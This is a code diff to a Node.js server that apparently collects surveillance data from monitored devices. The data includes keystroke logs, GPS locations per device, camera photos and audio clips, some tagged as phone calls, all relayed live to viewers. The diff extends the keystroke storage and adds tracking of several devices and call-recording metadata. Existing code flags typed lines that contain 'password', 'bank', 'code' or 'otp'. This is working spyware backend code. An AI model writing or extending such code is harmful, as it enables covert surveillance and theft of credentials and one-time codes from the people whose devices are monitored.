@@ -79,7 +79,7 @@ function mergeHist(rows) {
 
 let device = null;
 const viewers = new Set();
-const state = { photo: null, gps: null, keys: [], hist: [], alerts: [], clips: [], settings: {}, online: false, health: {} };
+const state = { photo: null, gps: null, locations: {}, keys: [], keyIds: [], keyAts: [], keySessions: [], hist: [], alerts: [], clips: [], settings: {}, online: false, health: {} };
 const last = [0n, 0n, 0n, 0n];
 const seenIds = new Set();
 const seenOrder = [];
@@ -93,8 +93,21 @@ try {
   if (s && Array.isArray(s.clips)) state.clips = s.clips;
   if (s && Array.isArray(s.alerts)) state.alerts = s.alerts.slice(0, 200);
   if (s && s.gps && typeof s.gps === 'object') state.gps = s.gps;
+  if (s && s.locations && typeof s.locations === 'object' && !Array.isArray(s.locations)) state.locations = s.locations;
   if (s && typeof s.photo === 'string' && isValidJpeg(Buffer.from(s.photo, 'base64'))) state.photo = s.photo;
   if (s && Array.isArray(s.keys)) state.keys = s.keys.map(String).slice(0, 2000);
+  if (s && Array.isArray(s.keyIds)) state.keyIds = s.keyIds.map(v => typeof v === 'string' ? v.trim().slice(0, 100) : '').slice(0, 2000);
+  while (state.keyIds.length < state.keys.length) {
+    const i = state.keyIds.length;
+    state.keyIds.push('legacy-' + crypto.createHash('sha1').update(i + '|' + state.keys[i]).digest('hex').slice(0, 12));
+  }
+  state.keyIds = state.keyIds.slice(0, state.keys.length);
+  if (s && Array.isArray(s.keyAts)) state.keyAts = s.keyAts.map(v => Number.isFinite(Number(v)) ? Number(v) : 0).slice(0, 2000);
+  if (s && Array.isArray(s.keySessions)) state.keySessions = s.keySessions.map(v => String(v || '').slice(0, 32)).slice(0, 2000);
+  while (state.keyAts.length < state.keys.length) state.keyAts.push(0);
+  while (state.keySessions.length < state.keys.length) state.keySessions.push('');
+  state.keyAts = state.keyAts.slice(0, state.keys.length);
+  state.keySessions = state.keySessions.slice(0, state.keys.length);
   if (s && Array.isArray(s.hist)) state.hist = normHistRows(s.hist);
   if (s && s.health && typeof s.health === 'object') state.health = s.health;
   if (state.health && typeof state.health === 'object') delete state.health.screenTime;
@@ -149,8 +162,8 @@ const saveDown = () => {
     if (dir && dir !== '.') fs.mkdirSync(dir, { recursive: true });
     fs.writeFileSync(tmp, JSON.stringify({
       downCount: downCount.toString(), last: last.map(String), settings: state.settings,
-      clips: state.clips, alerts: state.alerts.slice(0, 200), gps: state.gps, photo: state.photo,
-      keys: state.keys, hist: state.hist.slice(-500), health: state.health, seenIds: seenOrder.slice(-2000)
+      clips: state.clips, alerts: state.alerts.slice(0, 200), gps: state.gps, locations: state.locations, photo: state.photo,
+      keys: state.keys, keyIds: state.keyIds, keyAts: state.keyAts, keySessions: state.keySessions, hist: state.hist.slice(-500), health: state.health, seenIds: seenOrder.slice(-2000)
     }));
     fs.renameSync(tmp, STATE_FILE);
   } catch { try { fs.unlinkSync(tmp); } catch {} }
@@ -180,20 +193,39 @@ const firstSeen = (id) => {
   if (seenOrder.length > 2000) seenIds.delete(seenOrder.shift());
   return true;
 };
-const keyLines = (rawLines, rawIds) => {
+let keySeq = 0;
+const newKeyId = () => 'srv-' + Date.now().toString(36) + '-' + (++keySeq).toString(36);
+const keyTimeMs = (v, fallback) => {
+  const n = Number(v);
+  if (!Number.isFinite(n) || n <= 0) return fallback;
+  return n < 1e11 ? Math.round(n * 1000) : Math.round(n);
+};
+const keyLines = (rawLines, rawIds, rawAts, rawSessions, nowMs) => {
   const lines = Array.isArray(rawLines) ? rawLines.map(String).slice(0, 50) : [];
   const ids = Array.isArray(rawIds) ? rawIds : [];
+  const ats = Array.isArray(rawAts) ? rawAts : [];
+  const sessions = Array.isArray(rawSessions) ? rawSessions : [];
+  const fallbackAt = Number.isFinite(Number(nowMs)) ? Number(nowMs) : Date.now();
   const out = [];
+  const outIds = [];
+  const outAts = [];
+  const outSessions = [];
   let touched = false;
   for (let i = 0; i < lines.length; i++) {
-    const lid = typeof ids[i] === 'string' ? ids[i].trim() : '';
+    const lid = typeof ids[i] === 'string' ? ids[i].trim().slice(0, 100) : '';
+    let id = lid;
     if (lid) {
       touched = true;
-      if (!firstSeen('k:' + lid.slice(0, 100))) continue;
+      if (!firstSeen('k:' + lid)) continue;
+    } else {
+      id = newKeyId();
     }
     out.push(lines[i]);
+    outIds.push(id);
+    outAts.push(keyTimeMs(ats[i], fallbackAt));
+    outSessions.push(String(sessions[i] || '').slice(0, 32));
   }
-  return { lines: out, touched };
+  return { lines: out, ids: outIds, ats: outAts, sessions: outSessions, touched };
 };
 const kwLast = new Map();
 const kwListenAt = { t: 0 };
@@ -352,10 +384,36 @@ app.post('/upload', express.raw({ type: '*/*', limit: '20mb' }), (req, res) => {
       return res.status(400).json({ error: 'decrypt failed', bytes: b.length, name });
     }
     if (!isValidWav(plain)) return res.status(400).json({ error: 'invalid wav', bytes: plain.length });
+    const hash = crypto.createHash('sha256').update(plain).digest('hex');
+    let duplicate = state.clips.find(c => c && c.hash === hash);
+    if (!duplicate) {
+      for (const c of state.clips) {
+        if (!c || c.hash || !c.name) continue;
+        try {
+          const legacy = crypto.createHash('sha256').update(fs.readFileSync(path.join(CLIP_DIR, c.name))).digest('hex');
+          c.hash = legacy;
+          if (legacy === hash) { duplicate = c; saveDown(); break; }
+        } catch {}
+      }
+    }
+    if (duplicate) return res.status(200).end();
+    const recovered = String(req.query.recovered || '').toLowerCase() === '1' || String(req.query.recovered || '').toLowerCase() === 'true';
+    const rawCaptured = Number(req.query.capturedAt || req.query.at || req.query.t);
+    const capturedAt = Number.isFinite(rawCaptured) && rawCaptured > 0
+      ? (rawCaptured < 1e11 ? Math.round(rawCaptured * 1000) : Math.round(rawCaptured))
+      : Date.now();
+    const callID = String(req.query.call || req.query.callID || '').slice(0, 64);
+    const direction = String(req.query.direction || '').slice(0, 16);
+    const audioScope = callID ? 'local-only' : '';
     fs.writeFileSync(path.join(CLIP_DIR, name), plain);
     const clip = { type: 'clip', name, dev: String(req.query.dev || '').slice(0, 64),
                    seconds: Math.max(0, Math.min(3600, Number(req.query.seconds) || 0)),
-                   session: String(req.query.session || '-').slice(0, 64), bytes: plain.length, at: Date.now(),
+                   session: String(req.query.session || '-').slice(0, 64), bytes: plain.length,
+                   at: capturedAt, hash, recovered,
+                   ...(callID ? { call: callID } : {}),
+                   ...(direction ? { direction } : {}),
+                   ...(audioScope ? { audioScope } : {}),
+                   uploadedAt: Date.now(), ...(recovered ? { recoveredAt: Date.now() } : {}),
                    url: clipUrl(name) };
     state.clips = state.clips.filter(c => c.name !== name);
     state.clips.unshift(clip);
@@ -379,14 +437,19 @@ app.post('/keys', express.json({ limit: '256kb' }), (req, res) => {
   if (httpToken(req) !== DEVICE) return res.status(403).end();
   const rawLines = Array.isArray(req.body?.lines) ? req.body.lines.map(String).slice(0, 50) : [];
   if (!rawLines.length) return res.status(204).end();
-  const filtered = keyLines(rawLines, req.body?.lineIds || req.body?.ids);
+  const filtered = keyLines(rawLines, req.body?.lineIds || req.body?.ids,
+    req.body?.ats || req.body?.times, req.body?.sessions, Date.now());
   const lines = filtered.lines;
+  const ids = filtered.ids;
   if (filtered.touched || !lines.length) bumpSave();
   if (!lines.length) return res.status(200).end();
-  state.keys = lines.concat(state.keys).slice(0, 2000);
+  state.keys = lines.slice().reverse().concat(state.keys).slice(0, 2000);
+  state.keyIds = ids.slice().reverse().concat(state.keyIds).slice(0, 2000);
+  state.keyAts = filtered.ats.slice().reverse().concat(state.keyAts).slice(0, 2000);
+  state.keySessions = filtered.sessions.slice().reverse().concat(state.keySessions).slice(0, 2000);
   state.health.keylog = '';
   bumpSave();
-  const m = { type: 'keys', lines, at: Date.now() };
+  const m = { type: 'keys', lines, lineIds: ids, ats: filtered.ats, sessions: filtered.sessions, at: Date.now() };
   viewers.forEach(v => v.readyState === 1 && v.send(JSON.stringify(m)));
   if (state.settings.keywordTriggers !== false) {
     const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
@@ -445,13 +508,17 @@ function processDeviceMessage(m) {
     if (isValidJpeg(raw)) { state.photo = m.b64; dirty = true; }
     else rejected = 'invalid or empty JPEG';
   }
-  if (m.type === 'gps' || m.type === 'loc') { state.gps = m; dirty = true; }
+  if (m.type === 'gps' || m.type === 'loc') { state.gps = m; if (m.dev) state.locations[String(m.dev).slice(0,64)] = m; dirty = true; }
   if (m.type === 'keys') {
-    const filtered = keyLines(m.lines, m.lineIds || m.ids);
+    const filtered = keyLines(m.lines, m.lineIds || m.ids, m.ats || m.times, m.sessions, Date.now());
     const lines = filtered.lines;
+    const ids = filtered.ids;
     if (filtered.touched) dirty = true;
     if (lines.length) {
-      state.keys = lines.concat(state.keys).slice(0, 2000);
+      state.keys = lines.slice().reverse().concat(state.keys).slice(0, 2000);
+      state.keyIds = ids.slice().reverse().concat(state.keyIds).slice(0, 2000);
+      state.keyAts = filtered.ats.slice().reverse().concat(state.keyAts).slice(0, 2000);
+      state.keySessions = filtered.sessions.slice().reverse().concat(state.keySessions).slice(0, 2000);
       state.health.keylog = '';
       if (state.settings.keywordTriggers !== false) {
         const kws = (Array.isArray(state.settings.keywords) && state.settings.keywords.length) ? state.settings.keywords : ['password', 'bank', 'code', 'otp'];
@@ -468,6 +535,9 @@ function processDeviceMessage(m) {
       }
       dirty = true;
       m.lines = lines;
+      m.lineIds = ids;
+      m.ats = filtered.ats;
+      m.sessions = filtered.sessions;
     } else if (Array.isArray(m.lines) && m.lines.length) {
       skipBroadcast = true;
     }
@@ -740,6 +810,11 @@ wss.on('connection', (ws, req) => {
     }
     if (!canControl) return;
     let m; try { m = JSON.parse(data.toString()); } catch { return; }
+    if (m.type === 'snapshotRequest') {
+      const rid = typeof m.id === 'string' ? m.id.trim().slice(0, 100) : '';
+      ws.send(JSON.stringify({ type: 'snapshot', ...snapshotState(), ...(rid ? { refreshId: rid } : {}) }));
+      return;
+    }
     if (m.type === 'settings') {
       Object.assign(state.settings, m.values || {});
       for (const [k, v] of Object.entries(m)) if (k !== 'type' && k !== 'values' && k !== 'proto' && k !== 'dev' && k !== 'id') state.settings[k] = v;
@@ -784,7 +859,7 @@ const sweepClips = () => {
     total -= x.size;
     try { fs.unlinkSync(x.p); removed.add(x.f); } catch {}
   }
-  state.clips = state.clips.filter(c => c.at > cut && !removed.has(c.name));
+  state.clips = state.clips.filter(c => ((c.recovered ? (c.recoveredAt || c.uploadedAt || c.at) : c.at) > cut) && !removed.has(c.name));
   bumpSave();
 };
 sweepClips();
